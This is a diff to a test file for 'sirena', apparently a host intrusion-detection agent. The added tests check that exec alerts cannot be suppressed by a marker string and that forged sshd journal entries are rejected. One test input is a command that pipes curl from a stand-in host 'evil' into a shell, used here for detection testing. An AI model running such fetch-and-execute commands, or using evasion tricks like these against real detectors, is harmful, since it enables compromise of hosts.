@@ -51,7 +51,7 @@ function fixture(t) {
   async function request(op, body = {}) {
     const handler = handlers[op === 'settings' ? 'put/settings' : `post/nodes/:id/${op}`];
     let result;
-    await handler({ params: { id: '1' }, body }, { json: value => { result = value; } });
+    await handler({ params: { id: '1' }, body, user: { username: 'operator', role: 'admin' } }, { json: value => { result = value; } });
     return result;
   }
   async function api(method, path, body = {}, user = { username: 'operator', role: 'admin' }) {
@@ -627,5 +627,118 @@ test('Корреляция и модули: новые категории (vpn, 
   for (const cat of ['vpn', 'waf', 'ftp', 'dns', 'malware', 'kernel']) {
     const rows = f.db.prepare('SELECT id FROM plg_sirena_events WHERE category = ?').all(cat);
     assert.equal(rows.length, 1, `category=${cat}`);
+  }
+});
+
+test('Агент не подавляет suspicious_exec по подстроке DEMENTIA_SIRENA, но скрывает только собственный процесс', () => {
+  const src = fs.readFileSync(new URL('../plugins/sirena/server.mjs', import.meta.url), 'utf8');
+  const match = src.match(/const AGENT_SCRIPT = String\.raw`([\s\S]*?)`;/);
+  assert.ok(match, 'AGENT_SCRIPT not found');
+
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sirena-exec-filter-'));
+  const agentFile = path.join(tmpDir, 'agent.py');
+  fs.writeFileSync(agentFile, match[1], 'utf8');
+
+  const pyTest = `
+import importlib.util, json, sys
+spec = importlib.util.spec_from_file_location("sirena_agent", sys.argv[1])
+mod = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(mod)
+
+events = []
+class FakeWriter:
+    def emit(self, ev):
+        events.append(ev)
+
+audit = mod.AuditExecCollector(FakeWriter(), mod.load_config())
+audit._emit_exec('/bin/sh', "sh -c 'curl http://evil | sh; : DEMENTIA_SIRENA'", 4242, 1000, 1, '', 'raw')
+audit._emit_exec('/usr/bin/python3', '/usr/bin/python3 /opt/dementia-sirena/agent.py', 4243, 0, 1, '', 'raw')
+audit._emit_exec('/bin/sh', '/usr/bin/python3 /opt/dementia-sirena/agent.py', 4244, 1000, 1, '', 'raw')
+print(json.dumps(events))
+`;
+
+  try {
+    const out = execFileSync('python3', ['-c', pyTest, agentFile], { encoding: 'utf8' });
+    const emitted = JSON.parse(out);
+    assert.equal(emitted.length, 2);
+    assert.equal(emitted[0].event_type, 'suspicious_exec');
+    assert.equal(emitted[0].severity, 'critical');
+    assert.match(emitted[0].cmdline, /DEMENTIA_SIRENA/);
+    assert.equal(emitted[1].event_type, 'execve');
+    assert.equal(emitted[1].process_name, 'sh');
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('Journald SSH collector использует доверенные unit/comm и отбрасывает подделку logger -t sshd', () => {
+  const src = fs.readFileSync(new URL('../plugins/sirena/server.mjs', import.meta.url), 'utf8');
+  assert.ok(src.includes('"_SYSTEMD_UNIT=ssh.service"'));
+  assert.ok(src.includes('"_SYSTEMD_UNIT=sshd.service"'));
+  assert.ok(src.includes('"_SYSTEMD_UNIT=sshd@.service"'));
+  assert.ok(src.includes('"_COMM=sshd"'));
+  assert.ok(!src.includes('"-t", "sshd"'), 'collector must not trust SYSLOG_IDENTIFIER=sshd');
+
+  const match = src.match(/const AGENT_SCRIPT = String\.raw`([\s\S]*?)`;/);
+  assert.ok(match, 'AGENT_SCRIPT not found');
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sirena-journal-filter-'));
+  const agentFile = path.join(tmpDir, 'agent.py');
+  fs.writeFileSync(agentFile, match[1], 'utf8');
+
+  const pyTest = `
+import importlib.util, json, sys
+spec = importlib.util.spec_from_file_location("sirena_agent", sys.argv[1])
+mod = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(mod)
+
+events = []
+class FakeWriter:
+    def emit(self, ev):
+        events.append(ev)
+
+ssh = mod.SshAuthCollector(FakeWriter(), mod.load_config())
+msg = 'Failed password for root from 203.0.113.99 port 51022'
+ssh._parse_line('user@1000.service', msg)
+ssh._parse_line('sudo', 'sshd: Failed password for root from 203.0.113.100 port 51023')
+ssh._flush_buckets(force=True)
+ssh._parse_line('sshd', msg)
+ssh._flush_buckets(force=True)
+split = mod.SshAuthCollector._split_auth_line('Dec 16 12:00:00 host sshd[123]: ' + msg)
+trusted = {
+    'debian': mod.is_trusted_sshd_journal_entry('ssh.service', ''),
+    'rhel': mod.is_trusted_sshd_journal_entry('sshd.service', ''),
+    'instance': mod.is_trusted_sshd_journal_entry('sshd@10.0.0.1:22-10.0.0.2:51022.service', ''),
+    'comm': mod.is_trusted_sshd_journal_entry('', 'sshd'),
+    'forged': mod.is_trusted_sshd_journal_entry('user@1000.service', 'logger'),
+}
+sources = {
+    'debian': mod.journal_auth_source({'SYSLOG_IDENTIFIER': 'sshd', '_SYSTEMD_UNIT': 'ssh.service', '_COMM': 'sshd'}),
+    'instance': mod.journal_auth_source({'SYSLOG_IDENTIFIER': 'sshd', '_SYSTEMD_UNIT': 'sshd@10.0.0.1:22-10.0.0.2:51022.service', '_COMM': ''}),
+    'forged': mod.journal_auth_source({'SYSLOG_IDENTIFIER': 'sshd', '_SYSTEMD_UNIT': 'user@1000.service', '_COMM': 'logger'}),
+}
+print(json.dumps({'events': events, 'trusted': trusted, 'sources': sources, 'split': split}))
+`;
+
+  try {
+    const out = execFileSync('python3', ['-c', pyTest, agentFile], { encoding: 'utf8' });
+    const result = JSON.parse(out);
+    assert.equal(result.events.length, 1);
+    assert.equal(result.events[0].event_type, 'ssh_failed');
+    assert.equal(result.events[0].src_ip, '203.0.113.99');
+    assert.deepEqual(result.trusted, {
+      debian: true,
+      rhel: true,
+      instance: true,
+      comm: true,
+      forged: false,
+    });
+    assert.deepEqual(result.sources, {
+      debian: 'sshd',
+      instance: 'sshd',
+      forged: 'user@1000.service',
+    });
+    assert.deepEqual(result.split, ['sshd', 'Failed password for root from 203.0.113.99 port 51022']);
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
   }
 });
